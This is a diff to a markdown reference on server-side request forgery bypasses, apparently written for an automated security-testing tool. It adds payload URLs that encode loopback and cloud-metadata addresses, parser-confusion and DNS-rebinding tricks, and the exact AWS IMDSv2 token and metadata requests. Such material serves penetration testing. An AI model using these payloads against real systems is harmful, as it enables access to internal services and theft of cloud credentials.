@@ -148,18 +148,26 @@ If the application only allows fetching URLs matching `https://example.com/*`:
    target destination against the initial allowlist.
 
 ### Technique 2: Alternative IP Formats & Encodings
-URL parsers often fail to recognize alternative numerical representations of `127.0.0.1`:
-- **Decimal Notation**: `http://2130706433/` (`127 * 2^24 + 1`)
-- **Hexadecimal Notation**: `http://0x7f000001/` or `http://0x7f.0.0.1/`
-- **Octal Notation**: `http://017700000001/` or `http://0177.0.0.1/`
-- **Short Loopback**: `http://127.1/` or `http://0/`
-- **IPv6 Loopback**: `http://[::1]/` or `http://[::ffff:127.0.0.1]/`
-- **Decimal Cloud Metadata**: `http://2852039166/` (`169.254.169.254`)
+URL parsers often fail to recognize alternative numerical representations of loopback and metadata addresses:
+- **Zero Loopback (`0.0.0.0` or `http://0/`)**: In Linux environments, connecting to `0.0.0.0` routes directly to `127.0.0.1` while evading `^127\.` regex filters.
+- **Short Decimal Loopback**: `http://127.1/` or `http://127.0.1/`
+- **Decimal Notation**: `http://2130706433/` (`127 * 2^24 + 1`) or `http://2852039166/` (`169.254.169.254`)
+- **Hexadecimal Notation**: `http://0x7f000001/` or `http://0x7f.0.0.1/` or `http://0xa9fea9fe/`
+- **Octal Notation**: `http://017700000001/` or `http://0177.0.0.1/` or `http://025177524776/`
+- **IPv6 Loopback**: `http://[::1]/` or `http://[::ffff:127.0.0.1]/` or `http://[0:0:0:0:0:ffff:127.0.0.1]/`
 
 ### Technique 3: URL Parser Confusion & Delimiters
-- **Userinfo Trick**: `http://whitelisted.com@127.0.0.1/` or `http://127.0.0.1#whitelisted.com`
-- **DNS Pinning / Wildcard DNS**: `http://127.0.0.1.nip.io` or `http://localtest.me`
-- **Scheme-less URLs**: `//127.0.0.1/` (relies on client defaulting to `http:`)
+Differentials between the validation library and the backend HTTP client:
+- **Userinfo Trick**: `http://whitelisted.com@127.0.0.1/` or `http://expected-host.com:password@127.0.0.1/`. The parser considers `whitelisted.com` the host, while the HTTP fetcher connects to `127.0.0.1`.
+- **Hash / Fragment Truncation**: `http://127.0.0.1#whitelisted.com` or `http://127.0.0.1?@whitelisted.com`.
+- **DNS Pinning / Wildcard Rebinding**: `http://127.0.0.1.nip.io` or `http://localtest.me` or `http://7f000001.c0a80101.rbndr.us`.
+- **Scheme-less URLs**: `//127.0.0.1/` (relies on client defaulting to `http:`).
+- **IMDSv2 Handling**: If custom headers are injectable or method can be set to `PUT`:
+  1. Retrieve token: `PUT http://169.254.169.254/latest/api/token` with header `X-aws-ec2-metadata-token-ttl-seconds: 21600`.
+  2. Request metadata: `GET http://169.254.169.254/latest/meta-data/` with header `X-aws-ec2-metadata-token: <TOKEN>`.
+
+> [!TIP]
+> **Automated Parameter Fuzzing**: Call `fuzz_parameter(request_id="...", parameter_name="...", vulnerability_classes=["ssrf"])` to test IMDSv1, loopback variations, `0.0.0.0`, short IP `127.1`, IPv6 `[::1]`, and open redirects sequentially. The tool automatically correlates cloud metadata responses and anomalous internal reflections.
 
 ---
 
